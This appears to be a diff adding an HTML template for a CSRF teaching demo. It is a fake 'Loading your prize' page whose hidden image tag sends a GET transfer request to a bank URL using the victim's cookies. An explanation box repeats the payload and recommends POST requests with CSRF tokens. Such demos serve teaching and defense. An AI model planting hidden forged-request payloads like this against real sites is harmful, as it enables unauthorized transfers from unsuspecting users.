@@ -1,0 +1,48 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Loading your prize...</title>
+    <link rel="stylesheet" href="/attacker-style.css">
+</head>
+
+<body class="attacker-page">
+    <div class="attack-container">
+        <h1>⏳ Loading your prize...</h1>
+        <p class="subtitle">Please wait while we prepare your reward...</p>
+
+        <!-- GET-based CSRF Attack -->
+        <!-- This image tag silently sends a GET request to the bank's transfer endpoint -->
+        <!-- The browser attaches the victim's session cookies automatically! -->
+        <img src="<%= bankUrl %>/transfer?to=attacker&amount=2000" style="display:none"
+            onerror="document.getElementById('status').textContent='Prize is being processed...'" />
+
+        <div class="loader"></div>
+        <p id="status" class="status-text">Contacting prize server...</p>
+
+        <!-- Explanation -->
+        <div class="explain-box">
+            <h3>🔍 GET-based CSRF Attack</h3>
+            <div class="code-block">
+                <pre><code>&lt;img src="<%= bankUrl %>/transfer?to=attacker&amount=2000" style="display:none" /&gt;</code></pre>
+            </div>
+            <p><strong>What happened:</strong></p>
+            <ul>
+                <li>This page contains a hidden <code>&lt;img&gt;</code> tag</li>
+                <li>The <code>src</code> points to the bank's transfer endpoint</li>
+                <li>The browser automatically loads this "image" — sending a GET request</li>
+                <li>Your session cookies were sent along with the request</li>
+                <li>The bank processed the transfer as if YOU initiated it</li>
+                <li>₹2,000 was transferred to the attacker's account!</li>
+            </ul>
+            <p class="defense-note">🛡️ <strong>Defense:</strong> Never use GET requests for state-changing operations.
+                Use POST + CSRF tokens.</p>
+        </div>
+
+        <a href="/" class="btn-back">← Back to attacker site</a>
+    </div>
+</body>
+
+</html>
